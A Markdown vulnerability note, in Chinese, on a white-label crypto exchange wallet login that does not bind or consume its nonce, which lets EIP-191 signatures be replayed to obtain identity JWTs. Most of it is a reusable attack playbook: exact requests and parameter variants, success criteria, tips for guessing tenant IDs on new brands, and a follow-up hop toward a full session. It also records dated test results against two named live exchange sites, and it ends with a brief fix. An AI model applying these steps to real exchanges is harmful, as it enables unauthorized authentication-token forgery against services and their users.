@@ -1,0 +1,68 @@
+# 白标交易所用户中心钱包登录：nonce 不绑定 / 不消费 → EIP-191 签名无限重放
+
+## 结论
+`/uc/p/oauth/wallet/valid` 只执行 `ecrecover(signature) == publicAddress`：
+- 不校验 message 是否等于 `/uc/p/oauth/wallet/nonce` 下发的 nonce；
+- 不消费、不轮换 nonce（无一次性语义、无 TTL）；
+- nonce 参数传空串、传错误值、甚至完全不带该字段，都能签发 `verified:true` 的 WALLET 身份 JWT。
+
+后果：任何一次被捕获（代理日志 / 前端日志 / 钓鱼页 / 自建钱包自签）的 EIP-191 签名都可无限重放，反复换发新 JWT。因签名只与地址绑定，攻击者可对任意已知钱包地址复用他人签名，或直接为自己的地址自签后反复铸票。
+
+## 复现步骤（新目标通用，换 HOST 即可）
+1. 本地生成以太坊私钥/地址（`from eth_account import Account; Account.create()`），无需账号、无需绑定。
+2. `POST /uc/p/oauth/wallet/nonce`（form：`publicKey=0x<addr>`）取服务端 nonce —— 仅作对照。
+3. 对**任意固定非空字符串**（如 `hello`）做 EIP-191 personal_sign，**不要签 nonce**。
+4. `POST /uc/p/oauth/wallet/valid`（form）：
+   `publicKey=0x<addr>&publicAddress=0x<addr>&message=hello&signature=0x<SIG>&nonce=`
+   - `nonce` 传空 / 传 `000000` / 直接省略字段，三种都应回 `code:0`。
+5. 原样重复第 4 步（同一 signature，message 换任意非空串亦可）→ 仍然 `code:0`，证明无重放防护。
+
+## 成功判据
+```json
+{"code":0,"msg":"success","data":{"uuid":"...","name":"0x<addr>","verified":true,"token":"eyJ0eXAiOiJKV1Q..."}}
+```
+JWT payload（HS256）：`{"sub":"ThirdWalletToken","user":"{\"uuid\":\"...\",\"name\":\"0x...\",\"verified\":true,\"thirdType\":\"WALLET\",\"register\":false}"}`
+外层 `data.uuid` 每次变化，内层 `user.uuid` 按地址恒定。
+
+## 判据矩阵（区分「验签存在」与「nonce 缺失」）
+| 变体 | 预期 |
+|---|---|
+| nonce='' + message=hello + 正确签名 | code:0 verified:true |
+| 不带 nonce 字段 + message=任意非空 + 同一签名 | code:0 verified:true |
+| nonce=错误值 + message=hello + 同一签名 | code:0 verified:true |
+| message='' | invalid_message |
+| 他人私钥签名 + 我方 publicAddress | invalid_publicAddress |
+| JSON body 代替 form（部分实例） | invalid_publicKey |
+
+后三条是关键阴性/边界对照：签名与地址的验签是真做了，唯一缺的是 nonce/消息绑定与一次性消费。
+
+## 常见失败原因
+- message 为空 → `invalid_message`（所以要用非空串，签什么都行）。
+- signature 与 publicAddress 不是同一把私钥 → `invalid_publicAddress`。
+- 头字段 `platform` / `version` / `tenantId` 缺失或大小写不符 → 4xx 或空体；同族各品牌 tenantId 不同，需按目标试。
+- 请求体用 JSON 而非 form-urlencoded → 部分实例回 `invalid_publicKey`（aeget 实测）。
+- 走了会改写响应的代理 → 假阴性，务必确认回显原样。
+
+## 换票链（后续跳）
+`POST /uc/p/third/login` form `{token:<data.uuid>, loginType:<thirdType>}`。aeget.com 实例该功能全局关闭，对任意 token 恒回 `{"code":-1,"msg":"Third-party login is temporarily unavailable"}`，故当时仅拿到身份 JWT 而无完整会话；换到其它白标实例时需重测该跳是否开启。
+
+## 修复建议
+nonce 与地址/会话绑定、验签前要求 message 严格等于服务端签发的 nonce（或 nonce+domain+timestamp 规范消息），一次性消费并设短 TTL。
+
+---
+
+## 实例记录
+
+### 实例 B · www.basekx.com（2026-11-18，task#15 / finding_id=128，severity medium）
+- 自建钱包 `0x75Afb78C025565B08166189880e5D028b3eeb422`，头 `platform:web / version:1.0.0 / tenantId:1`。
+- nonce 端点回 `{"code":0,"msg":"success","data":"276728"}`（6 位数字）。
+- `nonce=''` + `message=hello` → `code:0 verified:true token:eyJ...`。
+- 不带 nonce 字段 + `message=xyz-signature-from-anywhere` → `code:0 verified:true`。
+- `nonce=000000`（错值）+ `message=hello` + 同一签名 → `code:0 verified:true`（无限重放成立）。
+- `message=''` → `invalid_message`；另一把私钥签名配我方地址 → `invalid_publicAddress`。
+- 结论：nonce 参数完全不参与校验，仅缺少消息/nonce 绑定。
+
+### 实例 A · aeget.com（2026-11-14 复核）
+- 对与 nonce 无关的固定串 `zzqx48357-fixed-message-not-nonce` 的 EIP-191 签名 → `code:0 verified:true` HS256 `ThirdWalletToken`；1.2s 后原样重放仍 `code:0`；`publicAddress=0x1111..` → `wallet_sign_error`（该实例文案与 basekx 的 invalid_publicAddress 不同）。
+- 前端 bundle 体例：`POST /uc/p/third/login` body `{token:<data.uuid>, loginType:<WALLET|METAMASK|GOOGLE>}`；实测恒回 `{"code":-1,"msg":"Third-party login is temporarily unavailable"}`（76B），tenantId 3/4/5 与 exchange.aeget.com 一致。
+- `/uc/p/oauth/token`、`/uc/p/login/wallet`、`/uc/p/oauth/wallet/login` → 403 Spring Security；WALLET JWT 打 `/uc/u/user/infos` 恒 403 空体。
